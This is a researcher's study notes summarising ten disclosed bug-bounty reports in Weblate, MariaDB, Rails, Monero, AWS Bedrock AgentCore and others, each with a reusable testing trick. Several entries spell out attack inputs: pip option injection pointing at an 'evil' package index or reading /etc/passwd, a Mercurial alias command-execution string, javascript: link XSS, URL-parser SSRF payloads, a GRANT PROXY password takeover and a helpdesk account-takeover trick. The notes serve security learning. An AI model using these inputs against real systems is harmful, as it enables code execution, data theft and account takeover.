@@ -1,0 +1,58 @@
+# HackerOne Hacktivity web-app notes, batch 10 (reports 91 to 100)
+
+Source: public disclosed reports, disclosed Sep 1 to Sep 16 2026. I read the first ~2,800 characters of each body. Cut-off reports are marked. Redacted parts are unreadable. No secrets from the originals are copied.
+
+---
+
+## 91. #3633123 AWS Bedrock AgentCore SDK: pip flag injection in `install_packages` (High, OS Command Injection)
+- Bug: blocklist rejects `; & | ` $` only. "Package names" like `--index-url https://evil/simple/ pkg` (point pip at an attacker index, so install-time code runs), `-r /etc/passwd` (file contents leak through pip errors), or a newline (second command) pass. The command string is built by joining names into `pip install ...`.
+- Trick: blocklists on shell or CLI argument strings fail. Test option injection (`--index-url`, `-r`, `--extra-index-url`, `-c`) and newlines. The right fix is an allowlist regex plus `--` and argv lists.
+- Method: PoC script shows the blocked case (`;`) first, then the bypasses. Needs only a normal authenticated Code Interpreter session.
+- Cut off in the PoC steps.
+
+## 92. #3621588 Monero: unsigned_txset change spoof lets a malicious hot wallet steal cold-signer change (High, Business Logic)
+- Bug: a compromised hot or watch-only wallet with the private view key forges an authenticated unsigned tx. Confirmation surfaces show an attacker-controlled output as "change", and the offline signer reconstructs it as change. A hybrid address (victim's public view key and attacker's spend key) makes the output spendable by the attacker.
+- Trick: in air-gapped or cold-signing flows, check whether "this is change" is verified by the signer or just trusted from the serialized data. Look at what the user is shown versus what is signed.
+- Method: lists affected, not-affected and unchecked versions as the program asks, a CVSS vector with reasoning and an honest trust-boundary precondition, and a local PoC test. Cut off.
+
+## 93. #3874004 Weblate: incomplete fix for CVE-2022-23915, Mercurial argument injection in `HgRepository.get_file()` (High, OS Command Injection)
+- Bug: `hg cat --rev <rev> <path>` has no `--` terminator. `Component.template` can start with `-`, so `--config=alias.cat=!<cmd>` turns `hg cat` into a shell alias. Reached through the Update RESX files add-on after a repository update.
+- Trick: for wrappers around git or hg, search `execute([...path])` for user-controlled paths without `--`. Mercurial `--config=alias.X=!cmd` is a known command-exec primitive (git has `--upload-pack`, `-c`).
+- Trick: look at old CVE fixes for sibling sinks that were missed.
+- Method: standalone runner that downloads the official sdist, verifies the SHA-256, uses the official container and real REST API and permission backend. States that the add-on permission behavior is only proof of reachability. Cut off.
+
+## 94. #3994016 Rails Action Text `to_markdown`: code and pre content escapes its delimiter (Medium, Stored XSS / Markdown injection)
+- Bug: text inside `<code>`/`<pre>` skips escaping and relies on the wrapping delimiter. Inline code with a blank line (also made by `<br><br>`) ends the paragraph so the span never closes. A fence spliced into an already-started line (heading, summary, table row) opens nothing. Result: `[click](javascript:...)` and raw `<`/`>` in output, which the normal `<a>` path would reject.
+- Trick: look at converters (HTML to Markdown, BBCode, etc.) for "exempt from escaping because delimited" cases, then break the delimiter. Blank lines, line-start rules, and nested contexts are the usual tools.
+- Method: drop-in test file against a pinned commit. Notes it is unreleased code (no released version affected) and separates it from the researcher's earlier report. Cut off.
+
+## 95. #3930102 Myndr: CORS reflects any `*.myndr.net` origin with credentials on admin panel (None severity, Improper Access Control)
+- Bug: `admin.myndr.net` reflects `Origin` for any subdomain, and also the `http://` origin, with `Access-Control-Allow-Credentials: true`. Any page on any subdomain can read authenticated responses, including CSRF nonces.
+- Trick: test `Origin` reflection with a sibling subdomain, with `http://`, `null`, and prefix or suffix variants. Real impact needs a foothold on a subdomain (XSS, takeover), so the report needs that chain.
+- Caveat: severity was marked "None" by the program, which suggests the subdomain precondition was seen as too weak. Cut off in the exploit chain.
+
+## 96. #3889667 MariaDB: ACL cache key collision between a role and a same-named socket user (Medium, Improper Authentication)
+- Bug: `acl_get()` keys the cache on `(ip, user, db)` but the result depends on `(host, ip, user, db)`. A UNIX-socket user has an empty IP, and role lookups use empty host and IP. After the socket user warms the cache, the role holder gets that user's DB privileges.
+- Trick: cache-key collisions. Look for caches where the key omits a dimension used to compute the value. Same name, different principal type.
+- Method: SQL repro with a clear expected versus observed result and four listed preconditions.
+
+## 97. #3876430 MariaDB: `GRANT PROXY` changes an admin's password (High, Improper Access Control)
+- Bug: with only `USAGE ON *.*`, `GRANT PROXY ON 'self'@'%' TO 'admin'@'%' IDENTIFIED VIA '' OR mysql_native_password USING PASSWORD('x')`. `has_auth()` checks only the first auth node. It is empty, so `check_alter_user()` is skipped, but the second method is stored. Attacker then logs in as admin.
+- Trick: multi-clause or list parsing: validation looks only at the first element, persistence stores all. Try empty first elements, duplicate clauses, `OR` chains.
+- Method: source links pinned to a commit, tested on the release and a development build. Needs the target `user@host` to exist and match the connection.
+- Cut off.
+
+## 98. #3825141 Weblate wlc: API token sent to a URL from an untrusted `.weblate` file (Medium, Info Disclosure)
+- Bug: `wlc` walks the CWD and every parent directory for `.weblate` config, which sets the API `url`. `$WLC_KEY` is not bound to a trusted URL source, so the token goes to whatever URL the file names (malicious PR, cloned repo).
+- Trick: CLI tools that auto-discover project config in the working tree. Combine attacker-controlled config with secrets from env vars. Walking parent directories widens the planted-file surface.
+- Method: contrasts with the origin-scoped `[keys]` lookup the maintainers already built, and the existing `normalize_request_url`, to show intent. Cut off.
+
+## 99. #3887969 Weblate wlc: SSRF through URL parser differential in `normalize_request_url` (High, SSRF)
+- Bug: origin check uses `urllib.parse.urlparse`, but the request goes through `requests` and `urllib3`, which treat a backslash before `@` differently (`urlparse` sees userinfo and takes the host after `@`; urllib3 takes the first token as host). A malicious server's paginated `next` URL passes the check but goes to an attacker host (internal services, cloud metadata).
+- Trick: parser differentials. Try `host\@evil`, `host#@evil`, `host\.evil`, and confirm with the real client libraries. This is the same family as the `@` trick in #86.
+- Method: names the commit, function names and a CVSS vector, with suggested severity. Cut off.
+
+## 100. #1534465 Rockstar support portal: "ticket trick" account access (High, Improper Access Control)
+- Bug: the support portal (helpdesk) does not verify email ownership at sign-up. The attacker signs up with a target company's address, then triggers a login or verification email from another site to that address. The helpdesk turns the incoming email into a ticket visible to the attacker, who clicks the login link.
+- Trick: helpdesk systems that create a company-address account without verifying it and expose inbound mail. Test: sign up as support@ or an org alias, then trigger magic-link or reset mails from other services.
+- Method: demonstrated on a workspace-management site that uses email login links. Details are redacted. Report is old (ID 1534465) but disclosed in Sep 2026.
